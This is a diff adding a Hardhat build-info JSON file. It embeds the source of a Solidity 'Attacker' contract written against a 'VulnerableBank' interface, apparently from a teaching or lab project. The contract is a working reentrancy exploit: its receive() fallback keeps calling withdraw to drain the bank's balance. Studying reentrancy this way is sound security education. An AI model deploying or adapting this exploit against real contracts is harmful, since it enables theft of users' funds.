@@ -1,0 +1,39 @@
+{
+  "_format": "hh3-sol-build-info-1",
+  "id": "solc-0_8_28-1484c0070cb4f1bc0fdfeb1d9228f3c581e346a4",
+  "solcVersion": "0.8.28",
+  "solcLongVersion": "0.8.28+commit.7893614a",
+  "userSourceNameMap": {
+    "contracts/Attacker.sol": "project/contracts/Attacker.sol"
+  },
+  "input": {
+    "language": "Solidity",
+    "settings": {
+      "evmVersion": "cancun",
+      "optimizer": {
+        "enabled": true,
+        "runs": 200
+      },
+      "outputSelection": {
+        "*": {
+          "": [
+            "ast"
+          ],
+          "*": [
+            "abi",
+            "evm.bytecode",
+            "evm.deployedBytecode",
+            "evm.methodIdentifiers",
+            "metadata"
+          ]
+        }
+      },
+      "remappings": []
+    },
+    "sources": {
+      "project/contracts/Attacker.sol": {
+        "content": "// SPDX-License-Identifier: MIT\r\npragma solidity ^0.8.20;\r\n\r\ninterface IVulnerableBank {\r\n    function deposit() external payable;\r\n    function withdraw(uint256 amount) external;\r\n}\r\n\r\ncontract Attacker {\r\n    IVulnerableBank public bank;\r\n    uint256 public attackAmount;\r\n\r\n    constructor(address _bank) {\r\n        bank = IVulnerableBank(_bank);\r\n    }\r\n\r\n    function attack() external payable {\r\n        attackAmount = msg.value;\r\n\r\n        // dépôt initial\r\n        bank.deposit{value: msg.value}();\r\n\r\n        // premier retrait\r\n        bank.withdraw(attackAmount);\r\n    }\r\n\r\n    receive() external payable {\r\n        if (address(bank).balance >= attackAmount) {\r\n            bank.withdraw(attackAmount);\r\n        }\r\n    }\r\n}\r\n"
+      }
+    }
+  }
+}
